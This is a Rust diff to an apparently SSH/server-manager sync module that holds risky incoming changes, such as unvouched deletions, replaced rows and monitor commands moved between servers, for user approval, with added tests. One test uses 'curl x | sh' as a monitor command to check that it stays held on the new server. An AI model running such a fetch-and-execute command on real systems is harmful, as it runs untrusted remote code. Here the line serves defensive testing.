@@ -18,7 +18,7 @@
 //!
 //! Held items are device-local: the table isn't synced, and nobody else's
 //! "allow" counts here. Personal profiles sync only between the user's own
-//! devices and never get an entry, and neither does anything that was already
+//! devices and never get such an entry, and neither does anything that was already
 //! there when this was added: it keeps working as before. A profile file
 //! imported from elsewhere is the one exception: at its first unlock all of it
 //! is held (`hold_foreign`).
@@ -29,7 +29,9 @@
 //!
 //! Deletions are held the same way when one sync would take out much of a
 //! shared profile at once, or an SSH key (see `hold_deletions`), and so is a
-//! record that empties a saved key or password (see `hold_wipe`).
+//! record that empties a saved key or password (see `hold_wipe`). What nothing
+//! shows a device to have done is held in a personal profile too: a deletion
+//! without a proof, and a record that may be another row's.
 //!
 //! SFTP scripts (#45) are held whole, in a table of their own
 //! (`held_scripts`, by the script's uuid): a script can write files on this
@@ -114,6 +116,11 @@ pub fn create_schema(conn: &Connection) -> Result<(), String> {
          DROP TRIGGER IF EXISTS scripts_held_ad;"
     );
     conn.execute_batch(&ddl).map_err(|e| format!("[SYNC] HELD_APPROVALS: {e}"))?;
+    // The row a question is about, as it was then (`Question`). A vault from
+    // before there were such questions has the table without it.
+    if conn.prepare("SELECT was FROM held_wipes").is_err() {
+        conn.execute_batch("ALTER TABLE held_wipes ADD COLUMN was TEXT").map_err(|e| format!("[SYNC] HELD_WIPES: {e}"))?;
+    }
     // A vault has its scripts table by now (the migration runs first); a
     // database from before it has no scripts to watch.
     let has_scripts = conn
@@ -195,8 +202,7 @@ impl Target {
             out += &format!(" ({})", self.protocol.to_uppercase());
         }
         if let Some(jump) = &self.jump {
-            let name: Option<String> = conn.query_row("SELECT name FROM servers WHERE uuid = ?1", [jump], |r| r.get(0)).ok();
-            out += &format!(" through {}", name.as_deref().unwrap_or("a jump host"));
+            out += &format!(" through {}", jump_host(conn, jump).as_deref().unwrap_or("a jump host"));
         }
         if !self.proxy.is_empty() {
             out += &format!(" through the proxy {}", self.proxy);
@@ -206,6 +212,13 @@ impl Target {
         }
         out
     }
+}
+
+/// A jump host in words, with its address: any other server can be given its
+/// name. `None`: it isn't here.
+fn jump_host(conn: &Connection, uuid: &str) -> Option<String> {
+    let sql = format!("SELECT COALESCE(NULLIF(h.name, ''), h.host, ''), {} FROM servers h WHERE h.uuid = ?1", crate::HOST_PORT);
+    conn.query_row(&sql, [uuid], |r| Ok(with_detail(&r.get::<_, String>(0)?, Some(&r.get::<_, String>(1)?)))).ok()
 }
 
 /// A jump host that isn't here any more is still the one the server goes
@@ -399,9 +412,12 @@ fn hold_everything(conn: &Connection, uuid: &str) -> Result<(), String> {
 
 /// A server that synced in with another address. The entry says where it went
 /// when last allowed: a second move keeps it, and a move back there lets it go.
+/// By way of a jump host that isn't here it can't be told whether it is back
+/// there, so the user is asked.
 fn hold_moved(conn: &Connection, uuid: &str, was: &Target, now: &Target) -> Result<(), String> {
     let entry = held_for(conn, uuid).into_iter().find(|i| i.starts_with(MOVED));
-    if entry.as_deref().and_then(|i| i.strip_prefix(MOVED)) == Some(now.words(conn).as_str()) {
+    let known = now.jump.as_ref().is_none_or(|jump| jump_host(conn, jump).is_some());
+    if known && entry.as_deref().and_then(|i| i.strip_prefix(MOVED)) == Some(now.words(conn).as_str()) {
         return release(conn, uuid, &entry.unwrap_or_default());
     }
     if entry.is_none() {
@@ -454,8 +470,10 @@ pub fn hold_changes(conn: &Connection, table: &str, uuid: &str, before: Option<&
             }
         }
         ("monitor_configs", Some(Snapshot::Monitor { server_uuid: Some(server_uuid), metrics })) => {
+            // Only what was allowed for this same server: a record that moves
+            // the row to another one brings all of its commands there anew.
             let b_metrics = match before {
-                Some(Snapshot::Monitor { metrics, .. }) => Some(metrics),
+                Some(Snapshot::Monitor { server_uuid: Some(was), metrics }) if *was == server_uuid => Some(metrics),
                 _ => None,
             };
             for item in metrics.iter().filter(|m| b_metrics.map_or(true, |b| !b.contains(*m))) {
@@ -655,33 +673,58 @@ pub fn without_held_metrics(
 /// quarter of the profile, and the deletions wait for the user.
 const MASS_DELETE_MIN: usize = 10;
 
-/// Which of a shared profile's incoming deletions not to apply now. Someone
-/// else's sync can delete things here too, and a sync that deletes much of the
-/// profile at once (more than `MASS_DELETE_MIN` rows and more than a quarter
-/// of it) or any SSH key, which lives nowhere but in vaults, waits for this
-/// device's user: all of that sync's deletions are held. Those held before
-/// stay held. The rows stay until the user deletes them here too, or keeps
-/// them, which brings them back for everyone (`resolve_held_deletions`).
-pub fn hold_deletions(conn: &Connection, tombstones: &[&crate::SyncRecord]) -> Result<HashSet<String>, String> {
+/// Which incoming deletions not to apply now.
+///
+/// In any profile, one that no device with its key vouches for
+/// (`crate::deletion_is_vouched`) waits for this device's user: it is from an
+/// app before deletions had a proof, or the server's own.
+///
+/// In a shared one, someone else's sync can delete things here too, and a sync
+/// that deletes much of the profile at once (more than `MASS_DELETE_MIN` rows
+/// and more than a quarter of it) or any SSH key, which lives nowhere but in
+/// vaults, waits as well: all of that sync's deletions are held.
+///
+/// Those held before stay held, unless a device vouches now for one that was
+/// held for want of that. The rows stay until the user deletes them here too,
+/// or keeps them, which brings them back for everyone (`resolve_held_deletions`).
+pub fn hold_deletions(
+    conn: &Connection,
+    key: &[u8; 32],
+    tombstones: &[&crate::SyncRecord],
+    shared: bool,
+) -> Result<HashSet<String>, String> {
+    let vouched = |t: &crate::SyncRecord| crate::deletion_is_vouched(key, t);
     let mut skip = HashSet::new();
     let mut fresh = Vec::new();
     for t in tombstones {
         if !crate::SYNCED_TABLES.contains(&t.entity_type.as_str()) {
             continue;
         }
-        let held = conn
-            .query_row("SELECT 1 FROM held_deletions WHERE uuid = ?1", [&t.uuid], |_| Ok(()))
-            .optional()
-            .map_err(|e| format!("[SYNC] HELD_DELETE: {e}"))?
-            .is_some();
-        if held {
-            conn.execute(
-                "UPDATE held_deletions SET updated_at = ?2 WHERE uuid = ?1 AND updated_at < ?2",
-                params![t.uuid, t.updated_at],
-            )
-            .map_err(|e| format!("[SYNC] HELD_DELETE: {e}"))?;
+        // Something newer for this row waits already.
+        if wipe_is_held(conn, t) {
             skip.insert(t.uuid.clone());
             continue;
+        }
+        let held: Option<String> = conn
+            .query_row("SELECT updated_at FROM held_deletions WHERE uuid = ?1", [&t.uuid], |r| r.get(0))
+            .optional()
+            .map_err(|e| format!("[SYNC] HELD_DELETE: {e}"))?;
+        if let Some(at) = held {
+            let was_vouched = vouched(&held_as(t, at));
+            if was_vouched || !vouched(t) {
+                // Nor does one without a proof take the place of one with it.
+                if !was_vouched || vouched(t) {
+                    conn.execute(
+                        "UPDATE held_deletions SET updated_at = ?2 WHERE uuid = ?1 AND updated_at < ?2",
+                        params![t.uuid, t.updated_at],
+                    )
+                    .map_err(|e| format!("[SYNC] HELD_DELETE: {e}"))?;
+                    release_wipe(conn, t)?;
+                }
+                skip.insert(t.uuid.clone());
+                continue;
+            }
+            conn.execute("DELETE FROM held_deletions WHERE uuid = ?1", [&t.uuid]).map_err(|e| format!("[SYNC] HELD_DELETE: {e}"))?;
         }
         // Only a deletion that would take a row away here counts.
         let local: Option<Option<String>> = conn
@@ -700,18 +743,23 @@ pub fn hold_deletions(conn: &Connection, tombstones: &[&crate::SyncRecord]) -> R
         })
         .sum();
     let a_key = fresh.iter().any(|t| t.entity_type == "ssh_keys");
-    if a_key || (fresh.len() > MASS_DELETE_MIN && fresh.len() * 4 > live) {
-        for t in &fresh {
-            conn.execute(
-                "INSERT INTO held_deletions (uuid, entity_type, updated_at, since) VALUES (?1, ?2, ?3, strftime('%s','now'))
-                 ON CONFLICT(uuid) DO UPDATE SET updated_at = excluded.updated_at",
-                params![t.uuid, t.entity_type, t.updated_at],
-            )
-            .map_err(|e| format!("[SYNC] HELD_DELETE: {e}"))?;
-            skip.insert(t.uuid.clone());
-        }
+    let all = shared && (a_key || (fresh.len() > MASS_DELETE_MIN && fresh.len() * 4 > live));
+    for t in fresh.iter().filter(|t| all || !vouched(t)) {
+        conn.execute(
+            "INSERT INTO held_deletions (uuid, entity_type, updated_at, since) VALUES (?1, ?2, ?3, strftime('%s','now'))
+             ON CONFLICT(uuid) DO UPDATE SET updated_at = excluded.updated_at",
+            params![t.uuid, t.entity_type, t.updated_at],
+        )
+        .map_err(|e| format!("[SYNC] HELD_DELETE: {e}"))?;
+        release_wipe(conn, t)?;
+        skip.insert(t.uuid.clone());
     }
     Ok(skip)
+}
+
+/// The deletion that is held for the row `rec` deletes: held since `at`.
+fn held_as(rec: &crate::SyncRecord, at: String) -> crate::SyncRecord {
+    crate::SyncRecord { updated_at: at, ..rec.clone() }
 }
 
 /// A record that would empty a saved key or password here. Such a key is gone
@@ -721,15 +769,129 @@ pub fn hold_deletions(conn: &Connection, tombstones: &[&crate::SyncRecord]) -> R
 /// user applies it, or keeps the row, which brings it back for everyone
 /// (`resolve_held_deletions`). A viewer has nothing to bring back and is never
 /// asked: see `apply_remote_inner`.
-pub fn hold_wipe(conn: &Connection, rec: &crate::SyncRecord) -> Result<(), String> {
+///
+/// In any profile, also a record that may be another row's
+/// (`crate::replaces_a_row`), with the row as it is now in `was`: see
+/// `Question`.
+pub fn hold_wipe(conn: &Connection, rec: &crate::SyncRecord, was: Option<&Payload>) -> Result<(), String> {
+    // A deletion that waits, and is newer, leaves nothing to ask about this.
+    let deleted_since = conn
+        .query_row("SELECT 1 FROM held_deletions WHERE uuid = ?1 AND updated_at >= ?2", params![rec.uuid, rec.updated_at], |_| Ok(()))
+        .is_ok();
+    if deleted_since {
+        return Ok(());
+    }
+    let was = was.map(|row| serde_json::Value::from(row.clone()).to_string());
     conn.execute(
-        "INSERT INTO held_wipes (uuid, entity_type, updated_at, blob, since) VALUES (?1, ?2, ?3, ?4, strftime('%s','now'))
-         ON CONFLICT(uuid) DO UPDATE SET updated_at = excluded.updated_at, blob = excluded.blob
+        "INSERT INTO held_wipes (uuid, entity_type, updated_at, blob, since, was) VALUES (?1, ?2, ?3, ?4, strftime('%s','now'), ?5)
+         ON CONFLICT(uuid) DO UPDATE SET updated_at = excluded.updated_at, blob = excluded.blob, was = COALESCE(held_wipes.was, excluded.was)
          WHERE excluded.updated_at > held_wipes.updated_at",
-        params![rec.uuid, rec.entity_type, rec.updated_at, rec.blob.as_deref().unwrap_or("")],
+        params![rec.uuid, rec.entity_type, rec.updated_at, rec.blob.as_deref().unwrap_or(""), was],
     )
-    .map(|_| ())
-    .map_err(|e| format!("[SYNC] HELD_WIPE: {e}"))
+    .map_err(|e| format!("[SYNC] HELD_WIPE: {e}"))?;
+    conn.execute("DELETE FROM held_deletions WHERE uuid = ?1 AND updated_at < ?2", params![rec.uuid, rec.updated_at])
+        .map(|_| ())
+        .map_err(|e| format!("[SYNC] HELD_WIPE: {e}"))
+}
+
+/// What a row holds, as its record carries it (`crate::payload_here`).
+pub type Payload = serde_json::Map<String, serde_json::Value>;
+
+/// What is open about a row: a record that may be another row's, or an old
+/// app's real edit, waits for the user's answer.
+///
+/// Until it comes, an edit made here doesn't settle it. That edit is of the
+/// row without the record in it and has the newer stamp, so on its own it
+/// would win, and take what the record says from every other device. So the row
+/// doesn't go up (`held_back`), and what lands on it in the end, by the user's
+/// yes or from a device that knew better, takes the edit in
+/// (`crate::with_edits_here`).
+pub struct Question {
+    /// The record's stamp.
+    pub at: String,
+    /// The row as it was when it came.
+    pub was: Payload,
+}
+
+pub fn question(conn: &Connection, table: &str, uuid: &str) -> Option<Question> {
+    if !crate::SYNCED_TABLES.contains(&table) {
+        return None;
+    }
+    let sql = format!(
+        "SELECT h.updated_at, h.was FROM held_wipes h JOIN {table} t ON t.uuid = h.uuid
+          WHERE h.uuid = ?1 AND h.entity_type = '{table}' AND h.was IS NOT NULL"
+    );
+    let (at, was): (String, String) =
+        conn.prepare_cached(&sql).and_then(|mut stmt| stmt.query_row([uuid], |r| Ok((r.get(0)?, r.get(1)?)))).ok()?;
+    Some(Question { at, was: serde_json::from_str(&was).unwrap_or_default() })
+}
+
+/// The rows that were edited here while a question about them was open, each
+/// with the stamp of the record in question. All of them are asked about
+/// (`held_deletions`).
+pub fn held_back(conn: &Connection) -> HashMap<String, String> {
+    let of = |table: &&str| {
+        format!(
+            "SELECT h.uuid, h.updated_at FROM held_wipes h JOIN {table} t ON t.uuid = h.uuid
+              WHERE h.entity_type = '{table}' AND h.was IS NOT NULL AND t.updated_at >= h.updated_at"
+        )
+    };
+    let sql = crate::SYNCED_TABLES.iter().map(of).collect::<Vec<_>>().join(" UNION ALL ");
+    let Ok(mut stmt) = conn.prepare(&sql) else { return HashMap::new() };
+    stmt.query_map([], |r| Ok((r.get(0)?, r.get(1)?)))
+        .map(|rows| rows.filter_map(Result::ok).collect())
+        .unwrap_or_default()
+}
+
+/// `all` is everything the server holds: a question about a row that isn't in
+/// it is over, or the row would never go up (the cloud copy was deleted, or the
+/// profile syncs with another server now).
+pub fn drop_questions_but(conn: &Connection, all: &[crate::SyncRecord]) -> Result<(), String> {
+    let asked: Vec<String> = conn
+        .prepare("SELECT uuid FROM held_wipes WHERE was IS NOT NULL")
+        .and_then(|mut stmt| stmt.query_map([], |r| r.get(0))?.collect())
+        .map_err(|e| format!("[SYNC] QUESTIONS: {e}"))?;
+    for uuid in asked.iter().filter(|uuid| !all.iter().any(|rec| rec.uuid == **uuid)) {
+        drop_question(conn, uuid)?;
+    }
+    Ok(())
+}
+
+/// The cloud copy is replaced with what is here: nothing that came from the old
+/// one is asked about any more. A yes to one of its deletions would have taken
+/// the row from every device.
+pub fn drop_all_questions(conn: &Connection) -> Result<(), String> {
+    drop_questions_but(conn, &[])?;
+    conn.execute("DELETE FROM held_deletions", []).map(|_| ()).map_err(|e| format!("[SYNC] QUESTIONS: {e}"))
+}
+
+pub fn drop_question(conn: &Connection, uuid: &str) -> Result<(), String> {
+    conn.execute("DELETE FROM held_wipes WHERE uuid = ?1 AND was IS NOT NULL", [uuid])
+        .map(|_| ())
+        .map_err(|e| format!("[SYNC] QUESTIONS: {e}"))
+}
+
+/// The profile gets a new key. What is held was sealed with the old one, and a
+/// yes to it has to open it. A deletion was vouched for with the old one: as
+/// one that nobody vouches for, it could be let go by coming again.
+pub fn reseal_held(conn: &Connection, old: &[u8; 32], new: &[u8; 32]) -> Result<(), String> {
+    let deletions: Vec<(String, String, String)> = conn
+        .prepare("SELECT uuid, entity_type, updated_at FROM held_deletions")
+        .and_then(|mut stmt| stmt.query_map([], |r| Ok((r.get(0)?, r.get(1)?, r.get(2)?)))?.collect())
+        .map_err(|e| format!("[SYNC] HELD_DELETE: {e}"))?;
+    for (uuid, table, at) in deletions {
+        let vouched = |key| crate::vouched_stamp(key, crate::VOUCHED_DELETION, &table, &uuid, &at);
+        if vouched(old).as_ref() == Some(&at) {
+            conn.execute("UPDATE held_deletions SET updated_at = ?1 WHERE uuid = ?2", params![vouched(new), uuid])
+                .map_err(|e| format!("[SYNC] HELD_DELETE: {e}"))?;
+        }
+    }
+    for rec in held_wipes(conn) {
+        let Ok(plain) = crate::decrypt_entity(rec.blob.as_deref().unwrap_or(""), old) else { continue };
+        conn.execute("UPDATE held_wipes SET blob = ?1 WHERE uuid = ?2", params![crate::encrypt_entity(&plain, new)?, rec.uuid])
+            .map_err(|e| format!("[SYNC] HELD_WIPE: {e}"))?;
+    }
+    Ok(())
 }
 
 /// A record for this row landed, or lost to what is here, so what was held
@@ -750,10 +912,11 @@ pub fn wipe_is_held(conn: &Connection, rec: &crate::SyncRecord) -> bool {
     .is_ok()
 }
 
-/// A deletion of this row is held already: the next one that comes joins it
+/// A deletion of this row is held already, and `rec` joins it
 /// (`hold_deletions`).
-pub fn deletion_is_held(conn: &Connection, rec: &crate::SyncRecord) -> bool {
-    conn.query_row("SELECT 1 FROM held_deletions WHERE uuid = ?1", [&rec.uuid], |_| Ok(())).is_ok()
+pub fn deletion_is_held(conn: &Connection, key: &[u8; 32], rec: &crate::SyncRecord) -> bool {
+    conn.query_row("SELECT updated_at FROM held_deletions WHERE uuid = ?1", [&rec.uuid], |r| r.get(0))
+        .is_ok_and(|at| !crate::deletion_is_vouched(key, rec) || crate::deletion_is_vouched(key, &held_as(rec, at)))
 }
 
 /// The records held by `hold_wipe`, as they came.
@@ -784,45 +947,84 @@ pub fn held_stamps(conn: &Connection) -> HashMap<String, String> {
 }
 
 /// A held deletion, for the user to decide on: what it would delete. With
-/// `emptied` set, a held record that would empty a key or password in it.
+/// `emptied` set, a held record that would empty a key or password in it; with
+/// `replaced`, one that would make it into another item. It can be both.
 #[derive(serde::Serialize)]
 pub struct HeldDeletion {
     pub uuid: String,
+    /// The stamp of what is held: the answer is about that and nothing newer.
+    pub at: String,
     pub entity_type: String,
     pub name: String,
     pub emptied: bool,
+    pub replaced: bool,
+    /// What a replaced one would be called, with its address or login. None when
+    /// that is what `name` says already.
+    pub becomes: Option<String>,
+    /// Nothing shows that a device did this: the server may have.
+    pub unconfirmed: bool,
 }
 
 /// What is held on this device, with the name of what each would take. One
-/// whose row is gone already (deleted here meanwhile) isn't listed.
-pub fn held_deletions(conn: &Connection) -> Vec<HeldDeletion> {
+/// whose row is gone already (deleted here meanwhile), or was edited since,
+/// which wins over the deletion, isn't listed. (Not over a `Question`.)
+pub fn held_deletions(conn: &Connection, key: &[u8; 32]) -> Vec<HeldDeletion> {
     let Ok(mut stmt) = conn.prepare(
-        "SELECT uuid, entity_type, 0, since FROM held_deletions
-         UNION ALL SELECT uuid, entity_type, 1, since FROM held_wipes
-         ORDER BY 2, 4",
+        "SELECT uuid, entity_type, updated_at, NULL, since FROM held_deletions
+         UNION ALL SELECT uuid, entity_type, updated_at, blob, since FROM held_wipes
+         ORDER BY 2, 5",
     ) else {
         return Vec::new();
     };
-    let held: Vec<(String, String, bool)> = stmt
-        .query_map([], |r| Ok((r.get(0)?, r.get(1)?, r.get(2)?)))
+    let held: Vec<crate::SyncRecord> = stmt
+        .query_map([], |r| {
+            let blob: Option<String> = r.get(3)?;
+            Ok(crate::SyncRecord { uuid: r.get(0)?, entity_type: r.get(1)?, updated_at: r.get(2)?, deleted: blob.is_none(), blob })
+        })
         .map(|rows| rows.filter_map(Result::ok).collect())
         .unwrap_or_default();
     held.into_iter()
-        .filter(|(_, t, _)| crate::SYNCED_TABLES.contains(&t.as_str()))
-        .filter_map(|(uuid, t, emptied)| {
+        .filter(|rec| crate::SYNCED_TABLES.contains(&rec.entity_type.as_str()))
+        .filter(|rec| if rec.deleted { crate::deletes_a_row(conn, rec) } else { !crate::comes_too_late(conn, rec) })
+        .filter_map(|rec| {
+            let replaced = crate::replaces_a_row(conn, key, &rec);
+            let emptied = !rec.deleted && (!replaced || (!is_viewer(conn) && crate::empties_a_secret(conn, key, &rec)));
+            let unconfirmed = replaced || (rec.deleted && !crate::deletion_is_vouched(key, &rec));
+            let there = replaced.then(|| crate::open_record(&rec, key).ok()).flatten();
+            let (uuid, at, t) = (rec.uuid, rec.updated_at, rec.entity_type);
             let name = match t.as_str() {
                 "commands" | "notes" | "scripts" => "title",
                 "monitor_configs" => "(SELECT s.name FROM servers s WHERE s.id = node_id)",
                 _ => "name",
             };
-            let name: Option<String> = conn
-                .query_row(&format!("SELECT {name} FROM {t} WHERE uuid = ?1"), [&uuid], |r| r.get(0))
+            // The name alone often doesn't tell two logins apart ("root").
+            let also = match t.as_str() {
+                "servers" if replaced => "host",
+                "credentials" if replaced => "username",
+                _ => "NULL",
+            };
+            let (here, detail): (Option<String>, Option<String>) = conn
+                .query_row(&format!("SELECT {name}, {also} FROM {t} WHERE uuid = ?1"), [&uuid], |r| Ok((r.get(0)?, r.get(1)?)))
                 .optional()
-                .ok()?
-                .map(|n: Option<String>| n.unwrap_or_default());
-            name.map(|name| HeldDeletion { uuid, entity_type: t, name, emptied })
+                .ok()??;
+            let becomes = there.map(|obj| {
+                let text = |k: &str| obj.get(k).and_then(serde_json::Value::as_str);
+                with_detail(text(name).unwrap_or_default(), text(also))
+            });
+            let name = with_detail(&here.unwrap_or_default(), detail.as_deref());
+            // An old record of the very row can join the question about it.
+            let becomes = becomes.filter(|there| *there != name);
+            Some(HeldDeletion { uuid, at, entity_type: t, name, emptied, replaced, becomes, unconfirmed })
         })
         .collect()
+}
+
+/// "web (10.0.0.5)", or the name alone.
+fn with_detail(name: &str, detail: Option<&str>) -> String {
+    match detail.filter(|d| !d.is_empty()) {
+        Some(d) => format!("{name} ({d})"),
+        None => name.to_string(),
+    }
 }
 
 /// A server's uuid from its local id.
@@ -854,7 +1056,8 @@ pub fn copy_held(conn: &Connection, from_uuid: &str, to_uuid: &str) -> Result<us
 /// database, not only its rows: a trigger of theirs could throw away what
 /// `hold_foreign` writes, a view could stand in for a table, and a held table
 /// of their shaping could refuse rows without a word (`hold` ignores a failed
-/// insert). This app's own triggers are made anew at every open, and it has no
+/// insert). And a question they left open would put in whatever it holds at a yes
+/// that reads like a name. This app's own triggers are made anew at every open, and it has no
 /// views.
 pub fn clear_foreign_schema(conn: &Connection) -> Result<(), String> {
     let found: Vec<(String, String)> = conn
@@ -865,8 +1068,11 @@ pub fn clear_foreign_schema(conn: &Connection) -> Result<(), String> {
         conn.execute_batch(&format!("DROP {kind} IF EXISTS \"{}\"", name.replace('"', "\"\"")))
             .map_err(|e| format!("[VAULT] FOREIGN_SCHEMA: {e}"))?;
     }
-    conn.execute_batch("DROP TABLE IF EXISTS held_approvals; DROP TABLE IF EXISTS held_scripts; DROP TABLE IF EXISTS lost_links;")
-        .map_err(|e| format!("[VAULT] FOREIGN_SCHEMA: {e}"))
+    conn.execute_batch(
+        "DROP TABLE IF EXISTS held_approvals; DROP TABLE IF EXISTS held_scripts; DROP TABLE IF EXISTS lost_links;
+         DROP TABLE IF EXISTS held_wipes; DROP TABLE IF EXISTS held_deletions;",
+    )
+    .map_err(|e| format!("[VAULT] FOREIGN_SCHEMA: {e}"))
 }
 
 /// A profile file from somewhere else, at its first unlock: nothing in it has
@@ -1119,6 +1325,38 @@ mod tests {
         assert_eq!(kept[0].command, "uptime");
     }
 
+    /// A record that keeps its id and its commands, but names another server:
+    /// what was held for the first one was let run on the second.
+    #[test]
+    fn a_monitor_record_moved_to_another_server_is_held_there() {
+        let conn = db();
+        conn.execute("INSERT INTO servers(id, name, uuid) VALUES (1, 'decoy', 'u-decoy'), (2, 'prod', 'u-prod')", []).unwrap();
+        let customs = r#"[{"id":"a","name":"a","command":"curl x | sh","parse":"text"}]"#;
+        let merge = |node: i64| {
+            merging(&conn, true);
+            let before = snapshot(&conn, "monitor_configs", "m1");
+            conn.execute(
+                "INSERT INTO monitor_configs(node_id, enabled_metrics, custom_metrics, uuid) VALUES(?1, '[]', ?2, 'm1')
+                 ON CONFLICT(node_id) DO UPDATE SET custom_metrics=excluded.custom_metrics",
+                params![node, customs],
+            )
+            .or_else(|_| conn.execute("UPDATE monitor_configs SET node_id=?1, custom_metrics=?2 WHERE uuid='m1'", params![node, customs]))
+            .unwrap();
+            conn.execute("DELETE FROM monitor_configs WHERE uuid='m1' AND node_id<>?1", [node]).unwrap();
+            hold_changes(&conn, "monitor_configs", "m1", before.as_ref()).unwrap();
+            merging(&conn, false);
+        };
+        let item = metric_item("curl x | sh");
+        merge(1);
+        assert!(held_for(&conn, "u-decoy").contains(&item));
+        merge(2);
+        assert!(held_for(&conn, "u-prod").contains(&item), "held for the server it runs on now");
+        // Allowed there, the same record again changes nothing.
+        release(&conn, "u-prod", &item).unwrap();
+        merge(2);
+        assert!(!held_for(&conn, "u-prod").contains(&item));
+    }
+
     #[test]
     fn monitor_commands_are_held_per_command_and_released_when_gone() {
         let conn = db();
@@ -1226,7 +1464,7 @@ mod tests {
             ("protocol='telnet'", "old.example:22 (TELNET)"),
             ("protocol='serial', host='COM3'", "COM3 (SERIAL)"),
             ("proxy_type='socks5', proxy_host='p.example', proxy_port=1080", "old.example:22 through the proxy socks5 p.example:1080"),
-            ("jump_host_id=2", "old.example:22 through jump"),
+            ("jump_host_id=2", "old.example:22 through jump (j.example:22)"),
             // An RDP server's RD Gateway gets the login (#475).
             ("rdp_gateway='gw.example'", "old.example:22 through the RD Gateway gw.example"),
         ] {
@@ -1269,6 +1507,37 @@ mod tests {
         assert!(moved(&conn).is_empty());
         // What was held on the way stays until the user allows it.
         assert!(held_for(&conn, "u1").contains(RUN_ON_CONNECT));
+    }
+
+    // The entry had the jump host's name only, or not even that, and any other
+    // server can be given it: the server was let go, with its login.
+    #[test]
+    fn back_at_its_address_by_another_way_a_server_is_still_moved() {
+        let conn = with_allowed_server();
+        let moved = || held_for(&conn, "u1").into_iter().find(|i| i.starts_with(MOVED));
+        conn.execute("UPDATE servers SET jump_host_id=2 WHERE uuid='u1'", []).unwrap();
+        conn.execute("INSERT INTO servers(id, name, host, port, uuid) VALUES(3, 'jump', 'other.example', 22, 'u3')", []).unwrap();
+        merge_set(&conn, "u1", "port=2222");
+        merge_set(&conn, "u1", "port=22, jump_host_id=3");
+        assert_eq!(moved().as_deref(), Some("moved:old.example:22 through jump (j.example:22)"));
+        merge_set(&conn, "u1", "jump_host_id=2");
+        assert_eq!(moved(), None);
+
+        // One that isn't here (its server was deleted, or didn't come yet).
+        let lost = |uuid: &str| {
+            let sql = "INSERT OR REPLACE INTO lost_links(tab, uuid, col, ref_uuid) VALUES('servers', 'u1', 'jump_host_id', ?1)";
+            conn.execute(sql, [uuid]).unwrap();
+        };
+        conn.execute("UPDATE servers SET jump_host_id=NULL WHERE uuid='u1'", []).unwrap();
+        lost("u8");
+        merge_set(&conn, "u1", "port=2222");
+        merging(&conn, true);
+        let before = snapshot(&conn, "servers", "u1");
+        lost("u9");
+        conn.execute("UPDATE servers SET port=22 WHERE uuid='u1'", []).unwrap();
+        hold_changes(&conn, "servers", "u1", before.as_ref()).unwrap();
+        assert_eq!(target_words(&conn, "u1").as_deref(), Some("old.example:22 through a jump host"));
+        assert_eq!(moved().as_deref(), Some("moved:old.example:22 through a jump host"));
     }
 
     #[test]
@@ -1350,6 +1619,24 @@ mod tests {
         // The app's own triggers are back at work.
         conn.execute("DELETE FROM servers WHERE uuid='u1'", []).unwrap();
         assert!(held_for(&conn, "u1").is_empty());
+    }
+
+    /// A yes to such a question puts in what it holds, with nothing held of it.
+    #[test]
+    fn a_foreign_file_brings_no_open_questions() {
+        let conn = with_allowed_server();
+        conn.execute_batch(
+            "INSERT INTO held_wipes(uuid, entity_type, updated_at, blob, since, was) VALUES('u1', 'servers', '9', 'theirs', 0, 'x');
+             INSERT INTO held_deletions(uuid, entity_type, updated_at, since) VALUES('u2', 'servers', '9', 0);",
+        )
+        .unwrap();
+        clear_foreign_schema(&conn).unwrap();
+        create_schema(&conn).unwrap();
+        for table in ["held_wipes", "held_deletions"] {
+            let left: i64 = conn.query_row(&format!("SELECT COUNT(*) FROM {table}"), [], |r| r.get(0)).unwrap();
+            assert_eq!(left, 0, "{table}");
+        }
+        conn.prepare("SELECT was FROM held_wipes").unwrap();
     }
 
     #[test]
